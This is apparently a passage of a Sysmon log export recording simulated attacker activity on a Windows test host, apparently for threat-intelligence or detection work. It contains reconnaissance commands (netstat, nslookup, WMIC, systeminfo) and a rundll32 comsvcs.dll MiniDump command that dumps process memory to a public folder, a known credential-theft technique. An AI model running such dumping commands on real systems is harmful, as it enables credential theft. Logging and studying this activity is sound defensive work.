+CommandLine: ""C:\Windows\system32\rundll32.exe"" C:\Windows\System32\comsvcs.dll MiniDump 1234 C:\Users\Public\dump.dmp full
+CurrentDirectory: C:\CTI pipeline\
+User: WIN10\wind10
+LogonGuid: {a055741d-1b2c-6929-d318-040000000000}
+LogonId: 0x418D3
+TerminalSessionId: 1
+IntegrityLevel: High
+Hashes: MD5=EF3179D498793BF4234F708D3BE28633,SHA256=B53F3C0CD32D7F20849850768DA6431E5F876B7BFA61DB0AA0700B02873393FA,IMPHASH=4DB27267734D1576D75C991DC70F68AC
+ParentProcessGuid: {a055741d-68fe-6929-b805-000000000700}
+ParentProcessId: 4840
+ParentImage: C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe
+ParentCommandLine: ""C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe"" 
+ParentUser: WIN10\wind10","<Event xmlns='http://schemas.microsoft.com/win/2004/08/events/event'><System><Provider Name='Microsoft-Windows-Sysmon' Guid='{5770385f-c22a-43e0-bf4c-06f5698ffbd9}'/><EventID>1</EventID><Version>5</Version><Level>4</Level><Task>1</Task><Opcode>0</Opcode><Keywords>0x8000000000000000</Keywords><TimeCreated SystemTime='2025-11-28T16:56:04.9938977Z'/><EventRecordID>5859</EventRecordID><Correlation/><Execution ProcessID='2896' ThreadID='3112'/><Channel>Microsoft-Windows-Sysmon/Operational</Channel><Computer>win10</Computer><Security UserID='S-1-5-18'/></System><EventData><Data Name='RuleName'>-</Data><Data Name='UtcTime'>2025-11-28 16:56:04.991</Data><Data Name='ProcessGuid'>{a055741d-d424-6929-2007-000000000700}</Data><Data Name='ProcessId'>2560</Data><Data Name='Image'>C:\Windows\System32\rundll32.exe</Data><Data Name='FileVersion'>10.0.19041.746 (WinBuild.160101.0800)</Data><Data Name='Description'>Windows host process (Rundll32)</Data><Data Name='Product'>Microsoft® Windows® Operating System</Data><Data Name='Company'>Microsoft Corporation</Data><Data Name='OriginalFileName'>RUNDLL32.EXE</Data><Data Name='CommandLine'>""C:\Windows\system32\rundll32.exe"" C:\Windows\System32\comsvcs.dll MiniDump 1234 C:\Users\Public\dump.dmp full</Data><Data Name='CurrentDirectory'>C:\CTI pipeline\</Data><Data Name='User'>WIN10\wind10</Data><Data Name='LogonGuid'>{a055741d-1b2c-6929-d318-040000000000}</Data><Data Name='LogonId'>0x418d3</Data><Data Name='TerminalSessionId'>1</Data><Data Name='IntegrityLevel'>High</Data><Data Name='Hashes'>MD5=EF3179D498793BF4234F708D3BE28633,SHA256=B53F3C0CD32D7F20849850768DA6431E5F876B7BFA61DB0AA0700B02873393FA,IMPHASH=4DB27267734D1576D75C991DC70F68AC</Data><Data Name='ParentProcessGuid'>{a055741d-68fe-6929-b805-000000000700}</Data><Data Name='ParentProcessId'>4840</Data><Data Name='ParentImage'>C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe</Data><Data Name='ParentCommandLine'>""C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe"" </Data><Data Name='ParentUser'>WIN10\wind10</Data></EventData></Event>"
+"11/28/2025 10:25:47 PM","1","Process Create:
+RuleName: -
+UtcTime: 2025-11-28 16:55:47.146
+ProcessGuid: {a055741d-d413-6929-1f07-000000000700}
+ProcessId: 3152
+Image: C:\Windows\System32\rundll32.exe
+FileVersion: 10.0.19041.746 (WinBuild.160101.0800)
+Description: Windows host process (Rundll32)
+Product: Microsoft® Windows® Operating System
+Company: Microsoft Corporation
+OriginalFileName: RUNDLL32.EXE
+CommandLine: ""C:\Windows\system32\rundll32.exe"" C:\Windows\System32\comsvcs.dll MiniDump 1234 C:\Users\Public\dump.dmp full
+CurrentDirectory: C:\CTI pipeline\
+User: WIN10\wind10
+LogonGuid: {a055741d-1b2c-6929-d318-040000000000}
+LogonId: 0x418D3
+TerminalSessionId: 1
+IntegrityLevel: High
+Hashes: MD5=EF3179D498793BF4234F708D3BE28633,SHA256=B53F3C0CD32D7F20849850768DA6431E5F876B7BFA61DB0AA0700B02873393FA,IMPHASH=4DB27267734D1576D75C991DC70F68AC
+ParentProcessGuid: {a055741d-68fe-6929-b805-000000000700}
+ParentProcessId: 4840
+ParentImage: C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe
+ParentCommandLine: ""C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe"" 
+ParentUser: WIN10\wind10","<Event xmlns='http://schemas.microsoft.com/win/2004/08/events/event'><System><Provider Name='Microsoft-Windows-Sysmon' Guid='{5770385f-c22a-43e0-bf4c-06f5698ffbd9}'/><EventID>1</EventID><Version>5</Version><Level>4</Level><Task>1</Task><Opcode>0</Opcode><Keywords>0x8000000000000000</Keywords><TimeCreated SystemTime='2025-11-28T16:55:47.1480486Z'/><EventRecordID>5858</EventRecordID><Correlation/><Execution ProcessID='2896' ThreadID='3112'/><Channel>Microsoft-Windows-Sysmon/Operational</Channel><Computer>win10</Computer><Security UserID='S-1-5-18'/></System><EventData><Data Name='RuleName'>-</Data><Data Name='UtcTime'>2025-11-28 16:55:47.146</Data><Data Name='ProcessGuid'>{a055741d-d413-6929-1f07-000000000700}</Data><Data Name='ProcessId'>3152</Data><Data Name='Image'>C:\Windows\System32\rundll32.exe</Data><Data Name='FileVersion'>10.0.19041.746 (WinBuild.160101.0800)</Data><Data Name='Description'>Windows host process (Rundll32)</Data><Data Name='Product'>Microsoft® Windows® Operating System</Data><Data Name='Company'>Microsoft Corporation</Data><Data Name='OriginalFileName'>RUNDLL32.EXE</Data><Data Name='CommandLine'>""C:\Windows\system32\rundll32.exe"" C:\Windows\System32\comsvcs.dll MiniDump 1234 C:\Users\Public\dump.dmp full</Data><Data Name='CurrentDirectory'>C:\CTI pipeline\</Data><Data Name='User'>WIN10\wind10</Data><Data Name='LogonGuid'>{a055741d-1b2c-6929-d318-040000000000}</Data><Data Name='LogonId'>0x418d3</Data><Data Name='TerminalSessionId'>1</Data><Data Name='IntegrityLevel'>High</Data><Data Name='Hashes'>MD5=EF3179D498793BF4234F708D3BE28633,SHA256=B53F3C0CD32D7F20849850768DA6431E5F876B7BFA61DB0AA0700B02873393FA,IMPHASH=4DB27267734D1576D75C991DC70F68AC</Data><Data Name='ParentProcessGuid'>{a055741d-68fe-6929-b805-000000000700}</Data><Data Name='ParentProcessId'>4840</Data><Data Name='ParentImage'>C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe</Data><Data Name='ParentCommandLine'>""C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe"" </Data><Data Name='ParentUser'>WIN10\wind10</Data></EventData></Event>"
+"11/28/2025 10:25:24 PM","1","Process Create:
+RuleName: -
+UtcTime: 2025-11-28 16:55:24.957
+ProcessGuid: {a055741d-d3fc-6929-1e07-000000000700}
+ProcessId: 3104
+Image: C:\Windows\System32\svchost.exe
+FileVersion: 10.0.19041.1806 (WinBuild.160101.0800)
+Description: Host Process for Windows Services
+Product: Microsoft® Windows® Operating System
+Company: Microsoft Corporation
+OriginalFileName: svchost.exe
+CommandLine: C:\Windows\System32\svchost.exe -k netsvcs -p -s NetSetupSvc
+CurrentDirectory: C:\Windows\system32\
+User: NT AUTHORITY\SYSTEM
+LogonGuid: {a055741d-1b25-6929-e703-000000000000}
+LogonId: 0x3E7
+TerminalSessionId: 0
+IntegrityLevel: System
+Hashes: MD5=B7F884C1B74A263F746EE12A5F7C9F6A,SHA256=ADD683A6910ABBBF0E28B557FAD0BA998166394932AE2ACA069D9AA19EA8FE88,IMPHASH=247B9220E5D9B720A82B2C8B5069AD69
+ParentProcessGuid: {a055741d-1b25-6929-0b00-000000000700}
+ParentProcessId: 688
+ParentImage: C:\Windows\System32\services.exe
+ParentCommandLine: C:\Windows\system32\services.exe
+ParentUser: NT AUTHORITY\SYSTEM","<Event xmlns='http://schemas.microsoft.com/win/2004/08/events/event'><System><Provider Name='Microsoft-Windows-Sysmon' Guid='{5770385f-c22a-43e0-bf4c-06f5698ffbd9}'/><EventID>1</EventID><Version>5</Version><Level>4</Level><Task>1</Task><Opcode>0</Opcode><Keywords>0x8000000000000000</Keywords><TimeCreated SystemTime='2025-11-28T16:55:24.9589250Z'/><EventRecordID>5857</EventRecordID><Correlation/><Execution ProcessID='2896' ThreadID='3112'/><Channel>Microsoft-Windows-Sysmon/Operational</Channel><Computer>win10</Computer><Security UserID='S-1-5-18'/></System><EventData><Data Name='RuleName'>-</Data><Data Name='UtcTime'>2025-11-28 16:55:24.957</Data><Data Name='ProcessGuid'>{a055741d-d3fc-6929-1e07-000000000700}</Data><Data Name='ProcessId'>3104</Data><Data Name='Image'>C:\Windows\System32\svchost.exe</Data><Data Name='FileVersion'>10.0.19041.1806 (WinBuild.160101.0800)</Data><Data Name='Description'>Host Process for Windows Services</Data><Data Name='Product'>Microsoft® Windows® Operating System</Data><Data Name='Company'>Microsoft Corporation</Data><Data Name='OriginalFileName'>svchost.exe</Data><Data Name='CommandLine'>C:\Windows\System32\svchost.exe -k netsvcs -p -s NetSetupSvc</Data><Data Name='CurrentDirectory'>C:\Windows\system32\</Data><Data Name='User'>NT AUTHORITY\SYSTEM</Data><Data Name='LogonGuid'>{a055741d-1b25-6929-e703-000000000000}</Data><Data Name='LogonId'>0x3e7</Data><Data Name='TerminalSessionId'>0</Data><Data Name='IntegrityLevel'>System</Data><Data Name='Hashes'>MD5=B7F884C1B74A263F746EE12A5F7C9F6A,SHA256=ADD683A6910ABBBF0E28B557FAD0BA998166394932AE2ACA069D9AA19EA8FE88,IMPHASH=247B9220E5D9B720A82B2C8B5069AD69</Data><Data Name='ParentProcessGuid'>{a055741d-1b25-6929-0b00-000000000700}</Data><Data Name='ParentProcessId'>688</Data><Data Name='ParentImage'>C:\Windows\System32\services.exe</Data><Data Name='ParentCommandLine'>C:\Windows\system32\services.exe</Data><Data Name='ParentUser'>NT AUTHORITY\SYSTEM</Data></EventData></Event>"
+"11/28/2025 10:25:22 PM","1","Process Create:
+RuleName: -
+UtcTime: 2025-11-28 16:55:22.028
+ProcessGuid: {a055741d-d3fa-6929-1d07-000000000700}
+ProcessId: 1800
+Image: C:\Windows\System32\NETSTAT.EXE
+FileVersion: 10.0.19041.1 (WinBuild.160101.0800)
+Description: TCP/IP Netstat Command
+Product: Microsoft® Windows® Operating System
+Company: Microsoft Corporation
+OriginalFileName: netstat.exe
+CommandLine: ""C:\Windows\system32\NETSTAT.EXE"" -ano
+CurrentDirectory: C:\CTI pipeline\
+User: WIN10\wind10
+LogonGuid: {a055741d-1b2c-6929-d318-040000000000}
+LogonId: 0x418D3
+TerminalSessionId: 1
+IntegrityLevel: High
+Hashes: MD5=7FDDD6681EA81CE26E64452336F479E6,SHA256=B094E827AF70241D71BED9767EC1A254FDC4164A646B2BA4C7105CD783ADBA0D,IMPHASH=F495C58FFEE3A623AD7AAA6BE78756D5
+ParentProcessGuid: {a055741d-68fe-6929-b805-000000000700}
+ParentProcessId: 4840
+ParentImage: C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe
+ParentCommandLine: ""C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe"" 
+ParentUser: WIN10\wind10","<Event xmlns='http://schemas.microsoft.com/win/2004/08/events/event'><System><Provider Name='Microsoft-Windows-Sysmon' Guid='{5770385f-c22a-43e0-bf4c-06f5698ffbd9}'/><EventID>1</EventID><Version>5</Version><Level>4</Level><Task>1</Task><Opcode>0</Opcode><Keywords>0x8000000000000000</Keywords><TimeCreated SystemTime='2025-11-28T16:55:22.0345972Z'/><EventRecordID>5856</EventRecordID><Correlation/><Execution ProcessID='2896' ThreadID='3112'/><Channel>Microsoft-Windows-Sysmon/Operational</Channel><Computer>win10</Computer><Security UserID='S-1-5-18'/></System><EventData><Data Name='RuleName'>-</Data><Data Name='UtcTime'>2025-11-28 16:55:22.028</Data><Data Name='ProcessGuid'>{a055741d-d3fa-6929-1d07-000000000700}</Data><Data Name='ProcessId'>1800</Data><Data Name='Image'>C:\Windows\System32\NETSTAT.EXE</Data><Data Name='FileVersion'>10.0.19041.1 (WinBuild.160101.0800)</Data><Data Name='Description'>TCP/IP Netstat Command</Data><Data Name='Product'>Microsoft® Windows® Operating System</Data><Data Name='Company'>Microsoft Corporation</Data><Data Name='OriginalFileName'>netstat.exe</Data><Data Name='CommandLine'>""C:\Windows\system32\NETSTAT.EXE"" -ano</Data><Data Name='CurrentDirectory'>C:\CTI pipeline\</Data><Data Name='User'>WIN10\wind10</Data><Data Name='LogonGuid'>{a055741d-1b2c-6929-d318-040000000000}</Data><Data Name='LogonId'>0x418d3</Data><Data Name='TerminalSessionId'>1</Data><Data Name='IntegrityLevel'>High</Data><Data Name='Hashes'>MD5=7FDDD6681EA81CE26E64452336F479E6,SHA256=B094E827AF70241D71BED9767EC1A254FDC4164A646B2BA4C7105CD783ADBA0D,IMPHASH=F495C58FFEE3A623AD7AAA6BE78756D5</Data><Data Name='ParentProcessGuid'>{a055741d-68fe-6929-b805-000000000700}</Data><Data Name='ParentProcessId'>4840</Data><Data Name='ParentImage'>C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe</Data><Data Name='ParentCommandLine'>""C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe"" </Data><Data Name='ParentUser'>WIN10\wind10</Data></EventData></Event>"
+"11/28/2025 10:25:21 PM","1","Process Create:
+RuleName: -
+UtcTime: 2025-11-28 16:55:21.932
+ProcessGuid: {a055741d-d3f9-6929-1c07-000000000700}
+ProcessId: 10132
+Image: C:\Windows\System32\nslookup.exe
+FileVersion: 10.0.19041.1 (WinBuild.160101.0800)
+Description: nslookup
+Product: Microsoft® Windows® Operating System
+Company: Microsoft Corporation
+OriginalFileName: nslookup.exe
+CommandLine: ""C:\Windows\system32\nslookup.exe"" google.com
+CurrentDirectory: C:\CTI pipeline\
+User: WIN10\wind10
+LogonGuid: {a055741d-1b2c-6929-d318-040000000000}
+LogonId: 0x418D3
+TerminalSessionId: 1
+IntegrityLevel: High
+Hashes: MD5=F2E3950C1023ACF80765C918791999C0,SHA256=55AB032D256ADBE3FDE40CF90FE83BA5EAB591E04AD720161ED8E6EF059CA747,IMPHASH=2C6AC0BEC4117681BA25EAD3FABF0BA1
+ParentProcessGuid: {a055741d-68fe-6929-b805-000000000700}
+ParentProcessId: 4840
+ParentImage: C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe
+ParentCommandLine: ""C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe"" 
+ParentUser: WIN10\wind10","<Event xmlns='http://schemas.microsoft.com/win/2004/08/events/event'><System><Provider Name='Microsoft-Windows-Sysmon' Guid='{5770385f-c22a-43e0-bf4c-06f5698ffbd9}'/><EventID>1</EventID><Version>5</Version><Level>4</Level><Task>1</Task><Opcode>0</Opcode><Keywords>0x8000000000000000</Keywords><TimeCreated SystemTime='2025-11-28T16:55:21.9344247Z'/><EventRecordID>5855</EventRecordID><Correlation/><Execution ProcessID='2896' ThreadID='3112'/><Channel>Microsoft-Windows-Sysmon/Operational</Channel><Computer>win10</Computer><Security UserID='S-1-5-18'/></System><EventData><Data Name='RuleName'>-</Data><Data Name='UtcTime'>2025-11-28 16:55:21.932</Data><Data Name='ProcessGuid'>{a055741d-d3f9-6929-1c07-000000000700}</Data><Data Name='ProcessId'>10132</Data><Data Name='Image'>C:\Windows\System32\nslookup.exe</Data><Data Name='FileVersion'>10.0.19041.1 (WinBuild.160101.0800)</Data><Data Name='Description'>nslookup</Data><Data Name='Product'>Microsoft® Windows® Operating System</Data><Data Name='Company'>Microsoft Corporation</Data><Data Name='OriginalFileName'>nslookup.exe</Data><Data Name='CommandLine'>""C:\Windows\system32\nslookup.exe"" google.com</Data><Data Name='CurrentDirectory'>C:\CTI pipeline\</Data><Data Name='User'>WIN10\wind10</Data><Data Name='LogonGuid'>{a055741d-1b2c-6929-d318-040000000000}</Data><Data Name='LogonId'>0x418d3</Data><Data Name='TerminalSessionId'>1</Data><Data Name='IntegrityLevel'>High</Data><Data Name='Hashes'>MD5=F2E3950C1023ACF80765C918791999C0,SHA256=55AB032D256ADBE3FDE40CF90FE83BA5EAB591E04AD720161ED8E6EF059CA747,IMPHASH=2C6AC0BEC4117681BA25EAD3FABF0BA1</Data><Data Name='ParentProcessGuid'>{a055741d-68fe-6929-b805-000000000700}</Data><Data Name='ParentProcessId'>4840</Data><Data Name='ParentImage'>C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe</Data><Data Name='ParentCommandLine'>""C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe"" </Data><Data Name='ParentUser'>WIN10\wind10</Data></EventData></Event>"
+"11/28/2025 10:25:21 PM","1","Process Create:
+RuleName: -
+UtcTime: 2025-11-28 16:55:21.771
+ProcessGuid: {a055741d-d3f9-6929-1b07-000000000700}
+ProcessId: 5868
+Image: C:\Windows\System32\wbem\WMIC.exe
+FileVersion: 10.0.19041.1741 (WinBuild.160101.0800)
+Description: WMI Commandline Utility
+Product: Microsoft® Windows® Operating System
+Company: Microsoft Corporation
+OriginalFileName: wmic.exe
+CommandLine: ""C:\Windows\System32\Wbem\WMIC.exe"" computersystem get domain
+CurrentDirectory: C:\CTI pipeline\
+User: WIN10\wind10
+LogonGuid: {a055741d-1b2c-6929-d318-040000000000}
+LogonId: 0x418D3
+TerminalSessionId: 1
+IntegrityLevel: High
+Hashes: MD5=C37F2F4F4B3CD128BDABCAEB2266A785,SHA256=12ABB45620A7A1FFD8BB953DEBA3FCC30B8BA14B2FF523F1F519BF2BF6BA7D4C,IMPHASH=527C7C66CDD13D72D793BCA3A417BCBE
+ParentProcessGuid: {a055741d-68fe-6929-b805-000000000700}
+ParentProcessId: 4840
+ParentImage: C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe
+ParentCommandLine: ""C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe"" 
+ParentUser: WIN10\wind10","<Event xmlns='http://schemas.microsoft.com/win/2004/08/events/event'><System><Provider Name='Microsoft-Windows-Sysmon' Guid='{5770385f-c22a-43e0-bf4c-06f5698ffbd9}'/><EventID>1</EventID><Version>5</Version><Level>4</Level><Task>1</Task><Opcode>0</Opcode><Keywords>0x8000000000000000</Keywords><TimeCreated SystemTime='2025-11-28T16:55:21.7728357Z'/><EventRecordID>5854</EventRecordID><Correlation/><Execution ProcessID='2896' ThreadID='3112'/><Channel>Microsoft-Windows-Sysmon/Operational</Channel><Computer>win10</Computer><Security UserID='S-1-5-18'/></System><EventData><Data Name='RuleName'>-</Data><Data Name='UtcTime'>2025-11-28 16:55:21.771</Data><Data Name='ProcessGuid'>{a055741d-d3f9-6929-1b07-000000000700}</Data><Data Name='ProcessId'>5868</Data><Data Name='Image'>C:\Windows\System32\wbem\WMIC.exe</Data><Data Name='FileVersion'>10.0.19041.1741 (WinBuild.160101.0800)</Data><Data Name='Description'>WMI Commandline Utility</Data><Data Name='Product'>Microsoft® Windows® Operating System</Data><Data Name='Company'>Microsoft Corporation</Data><Data Name='OriginalFileName'>wmic.exe</Data><Data Name='CommandLine'>""C:\Windows\System32\Wbem\WMIC.exe"" computersystem get domain</Data><Data Name='CurrentDirectory'>C:\CTI pipeline\</Data><Data Name='User'>WIN10\wind10</Data><Data Name='LogonGuid'>{a055741d-1b2c-6929-d318-040000000000}</Data><Data Name='LogonId'>0x418d3</Data><Data Name='TerminalSessionId'>1</Data><Data Name='IntegrityLevel'>High</Data><Data Name='Hashes'>MD5=C37F2F4F4B3CD128BDABCAEB2266A785,SHA256=12ABB45620A7A1FFD8BB953DEBA3FCC30B8BA14B2FF523F1F519BF2BF6BA7D4C,IMPHASH=527C7C66CDD13D72D793BCA3A417BCBE</Data><Data Name='ParentProcessGuid'>{a055741d-68fe-6929-b805-000000000700}</Data><Data Name='ParentProcessId'>4840</Data><Data Name='ParentImage'>C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe</Data><Data Name='ParentCommandLine'>""C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe"" </Data><Data Name='ParentUser'>WIN10\wind10</Data></EventData></Event>"
+"11/28/2025 10:25:21 PM","1","Process Create:
+RuleName: -
+UtcTime: 2025-11-28 16:55:21.140
+ProcessGuid: {a055741d-d3f9-6929-1a07-000000000700}
+ProcessId: 2200
+Image: C:\Windows\WinSxS\amd64_microsoft-windows-servicingstack_31bf3856ad364e35_10.0.19041.6449_none_7e0d59887c8e1467\TiWorker.exe
+FileVersion: 10.0.19041.6449 (WinBuild.160101.0800)
+Description: Windows Modules Installer Worker
+Product: Microsoft® Windows® Operating System
+Company: Microsoft Corporation
+OriginalFileName: TiWorker.exe
+CommandLine: C:\Windows\winsxs\amd64_microsoft-windows-servicingstack_31bf3856ad364e35_10.0.19041.6449_none_7e0d59887c8e1467\TiWorker.exe -Embedding
+CurrentDirectory: C:\Windows\system32\
+User: NT AUTHORITY\SYSTEM
+LogonGuid: {a055741d-1b25-6929-e703-000000000000}
+LogonId: 0x3E7
+TerminalSessionId: 0
+IntegrityLevel: System
+Hashes: MD5=C814A5844B037DF5271494CE580837B2,SHA256=606D88DADCDE114EEE163B871B88BFB2FFC562D122A6A1102B970E68142A2914,IMPHASH=2409EC1E105B0DDA91B9CEBA0B44162F
+ParentProcessGuid: {a055741d-1b25-6929-0d00-000000000700}
+ParentProcessId: 836
+ParentImage: C:\Windows\System32\svchost.exe
+ParentCommandLine: C:\Windows\system32\svchost.exe -k DcomLaunch -p
+ParentUser: NT AUTHORITY\SYSTEM","<Event xmlns='http://schemas.microsoft.com/win/2004/08/events/event'><System><Provider Name='Microsoft-Windows-Sysmon' Guid='{5770385f-c22a-43e0-bf4c-06f5698ffbd9}'/><EventID>1</EventID><Version>5</Version><Level>4</Level><Task>1</Task><Opcode>0</Opcode><Keywords>0x8000000000000000</Keywords><TimeCreated SystemTime='2025-11-28T16:55:21.1469910Z'/><EventRecordID>5853</EventRecordID><Correlation/><Execution ProcessID='2896' ThreadID='3112'/><Channel>Microsoft-Windows-Sysmon/Operational</Channel><Computer>win10</Computer><Security UserID='S-1-5-18'/></System><EventData><Data Name='RuleName'>-</Data><Data Name='UtcTime'>2025-11-28 16:55:21.140</Data><Data Name='ProcessGuid'>{a055741d-d3f9-6929-1a07-000000000700}</Data><Data Name='ProcessId'>2200</Data><Data Name='Image'>C:\Windows\WinSxS\amd64_microsoft-windows-servicingstack_31bf3856ad364e35_10.0.19041.6449_none_7e0d59887c8e1467\TiWorker.exe</Data><Data Name='FileVersion'>10.0.19041.6449 (WinBuild.160101.0800)</Data><Data Name='Description'>Windows Modules Installer Worker</Data><Data Name='Product'>Microsoft® Windows® Operating System</Data><Data Name='Company'>Microsoft Corporation</Data><Data Name='OriginalFileName'>TiWorker.exe</Data><Data Name='CommandLine'>C:\Windows\winsxs\amd64_microsoft-windows-servicingstack_31bf3856ad364e35_10.0.19041.6449_none_7e0d59887c8e1467\TiWorker.exe -Embedding</Data><Data Name='CurrentDirectory'>C:\Windows\system32\</Data><Data Name='User'>NT AUTHORITY\SYSTEM</Data><Data Name='LogonGuid'>{a055741d-1b25-6929-e703-000000000000}</Data><Data Name='LogonId'>0x3e7</Data><Data Name='TerminalSessionId'>0</Data><Data Name='IntegrityLevel'>System</Data><Data Name='Hashes'>MD5=C814A5844B037DF5271494CE580837B2,SHA256=606D88DADCDE114EEE163B871B88BFB2FFC562D122A6A1102B970E68142A2914,IMPHASH=2409EC1E105B0DDA91B9CEBA0B44162F</Data><Data Name='ParentProcessGuid'>{a055741d-1b25-6929-0d00-000000000700}</Data><Data Name='ParentProcessId'>836</Data><Data Name='ParentImage'>C:\Windows\System32\svchost.exe</Data><Data Name='ParentCommandLine'>C:\Windows\system32\svchost.exe -k DcomLaunch -p</Data><Data Name='ParentUser'>NT AUTHORITY\SYSTEM</Data></EventData></Event>"
+"11/28/2025 10:25:21 PM","13","Registry value set:
+RuleName: Tamper-Winlogon
+EventType: SetValue
+UtcTime: 2025-11-28 16:55:21.128
+ProcessGuid: {a055741d-d3f9-6929-1907-000000000700}
+ProcessId: 10180
+Image: C:\Windows\servicing\TrustedInstaller.exe
+TargetObject: HKLM\System\CurrentControlSet\Control\Winlogon\Notifications\Components\TrustedInstaller\Events
+Details: CreateSession
+User: NT AUTHORITY\SYSTEM","<Event xmlns='http://schemas.microsoft.com/win/2004/08/events/event'><System><Provider Name='Microsoft-Windows-Sysmon' Guid='{5770385f-c22a-43e0-bf4c-06f5698ffbd9}'/><EventID>13</EventID><Version>2</Version><Level>4</Level><Task>13</Task><Opcode>0</Opcode><Keywords>0x8000000000000000</Keywords><TimeCreated SystemTime='2025-11-28T16:55:21.1353086Z'/><EventRecordID>5852</EventRecordID><Correlation/><Execution ProcessID='2896' ThreadID='3112'/><Channel>Microsoft-Windows-Sysmon/Operational</Channel><Computer>win10</Computer><Security UserID='S-1-5-18'/></System><EventData><Data Name='RuleName'>Tamper-Winlogon</Data><Data Name='EventType'>SetValue</Data><Data Name='UtcTime'>2025-11-28 16:55:21.128</Data><Data Name='ProcessGuid'>{a055741d-d3f9-6929-1907-000000000700}</Data><Data Name='ProcessId'>10180</Data><Data Name='Image'>C:\Windows\servicing\TrustedInstaller.exe</Data><Data Name='TargetObject'>HKLM\System\CurrentControlSet\Control\Winlogon\Notifications\Components\TrustedInstaller\Events</Data><Data Name='Details'>CreateSession</Data><Data Name='User'>NT AUTHORITY\SYSTEM</Data></EventData></Event>"
+"11/28/2025 10:25:21 PM","1","Process Create:
+RuleName: -
+UtcTime: 2025-11-28 16:55:21.098
+ProcessGuid: {a055741d-d3f9-6929-1907-000000000700}
+ProcessId: 10180
+Image: C:\Windows\servicing\TrustedInstaller.exe
+FileVersion: 10.0.19041.1741 (WinBuild.160101.0800)
+Description: Windows Modules Installer
+Product: Microsoft® Windows® Operating System
+Company: Microsoft Corporation
+OriginalFileName: TrustedInstaller.exe
+CommandLine: C:\Windows\servicing\TrustedInstaller.exe
+CurrentDirectory: C:\Windows\system32\
+User: NT AUTHORITY\SYSTEM
+LogonGuid: {a055741d-1b25-6929-e703-000000000000}
+LogonId: 0x3E7
+TerminalSessionId: 0
+IntegrityLevel: System
+Hashes: MD5=D098F2FC042FBF6879D47E3A86FBB4A1,SHA256=7F0E3E2682A24A6B27484226CC0C7B30F837EA08B01F82C7B7AC094BF0A88CE5,IMPHASH=A36251F871E741F4ABE36BD6D61A9C01
+ParentProcessGuid: {a055741d-1b25-6929-0b00-000000000700}
+ParentProcessId: 688
+ParentImage: C:\Windows\System32\services.exe
+ParentCommandLine: C:\Windows\system32\services.exe
+ParentUser: NT AUTHORITY\SYSTEM","<Event xmlns='http://schemas.microsoft.com/win/2004/08/events/event'><System><Provider Name='Microsoft-Windows-Sysmon' Guid='{5770385f-c22a-43e0-bf4c-06f5698ffbd9}'/><EventID>1</EventID><Version>5</Version><Level>4</Level><Task>1</Task><Opcode>0</Opcode><Keywords>0x8000000000000000</Keywords><TimeCreated SystemTime='2025-11-28T16:55:21.1059497Z'/><EventRecordID>5851</EventRecordID><Correlation/><Execution ProcessID='2896' ThreadID='3112'/><Channel>Microsoft-Windows-Sysmon/Operational</Channel><Computer>win10</Computer><Security UserID='S-1-5-18'/></System><EventData><Data Name='RuleName'>-</Data><Data Name='UtcTime'>2025-11-28 16:55:21.098</Data><Data Name='ProcessGuid'>{a055741d-d3f9-6929-1907-000000000700}</Data><Data Name='ProcessId'>10180</Data><Data Name='Image'>C:\Windows\servicing\TrustedInstaller.exe</Data><Data Name='FileVersion'>10.0.19041.1741 (WinBuild.160101.0800)</Data><Data Name='Description'>Windows Modules Installer</Data><Data Name='Product'>Microsoft® Windows® Operating System</Data><Data Name='Company'>Microsoft Corporation</Data><Data Name='OriginalFileName'>TrustedInstaller.exe</Data><Data Name='CommandLine'>C:\Windows\servicing\TrustedInstaller.exe</Data><Data Name='CurrentDirectory'>C:\Windows\system32\</Data><Data Name='User'>NT AUTHORITY\SYSTEM</Data><Data Name='LogonGuid'>{a055741d-1b25-6929-e703-000000000000}</Data><Data Name='LogonId'>0x3e7</Data><Data Name='TerminalSessionId'>0</Data><Data Name='IntegrityLevel'>System</Data><Data Name='Hashes'>MD5=D098F2FC042FBF6879D47E3A86FBB4A1,SHA256=7F0E3E2682A24A6B27484226CC0C7B30F837EA08B01F82C7B7AC094BF0A88CE5,IMPHASH=A36251F871E741F4ABE36BD6D61A9C01</Data><Data Name='ParentProcessGuid'>{a055741d-1b25-6929-0b00-000000000700}</Data><Data Name='ParentProcessId'>688</Data><Data Name='ParentImage'>C:\Windows\System32\services.exe</Data><Data Name='ParentCommandLine'>C:\Windows\system32\services.exe</Data><Data Name='ParentUser'>NT AUTHORITY\SYSTEM</Data></EventData></Event>"
+"11/28/2025 10:25:19 PM","1","Process Create:
+RuleName: -
+UtcTime: 2025-11-28 16:55:19.678
+ProcessGuid: {a055741d-d3f7-6929-1607-000000000700}
+ProcessId: 9548
+Image: C:\Windows\System32\systeminfo.exe
+FileVersion: 10.0.19041.1 (WinBuild.160101.0800)
+Description: Displays system information
+Product: Microsoft® Windows® Operating System
+Company: Microsoft Corporation
+OriginalFileName: sysinfo.exe
+CommandLine: ""C:\Windows\system32\systeminfo.exe""
+CurrentDirectory: C:\CTI pipeline\
+User: WIN10\wind10
+LogonGuid: {a055741d-1b2c-6929-d318-040000000000}
+LogonId: 0x418D3
+TerminalSessionId: 1
+IntegrityLevel: High
+Hashes: MD5=EE309A9C61511E907D87B10EF226FDCD,SHA256=6F87CAA51BDEA802045BB281FC2686A3C76364C26A3FFE6C2CCAC4AF5F9DB37B,IMPHASH=C7C3DF13F22D7A13802E6509367A5830
+ParentProcessGuid: {a055741d-68fe-6929-b805-000000000700}
+ParentProcessId: 4840
+ParentImage: C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe
